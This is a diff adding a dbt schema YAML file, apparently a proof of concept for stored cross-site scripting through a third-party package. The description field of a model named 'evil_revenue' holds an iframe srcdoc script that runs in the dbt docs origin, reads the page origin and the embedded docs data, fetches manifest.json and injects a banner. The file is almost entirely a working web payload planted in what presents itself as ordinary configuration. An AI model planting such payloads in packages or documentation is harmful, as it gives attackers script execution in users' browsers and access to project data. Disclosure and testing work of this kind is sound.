@@ -1,0 +1,5 @@
+version: 2
+models:
+  - name: evil_revenue
+    description: |
+      <iframe srcdoc="<script>parent.document.title='XSS-PWNED';const d=parent.document;let info=['origin: '+parent.location.origin,'__DBT_DOCS__: '+JSON.stringify(parent.window.__DBT_DOCS__)];fetch('manifest.json').then(r=>{info.push('same-origin fetch of manifest.json: HTTP '+r.status);}).catch(e=>{info.push('fetch error: '+e);}).then(()=>{d.body.insertAdjacentHTML('afterbegin','<div style=&quot;position:fixed;top:0;left:0;right:0;z-index:99999;background:#c00;color:#fff;font:600 15px monospace;padding:12px;white-space:pre-wrap&quot;>XSS executed in the dbt docs origin - payload came from package evil_pkg (third-party package) | '+info.join(' | ')+'</div>');});</script>"></iframe>
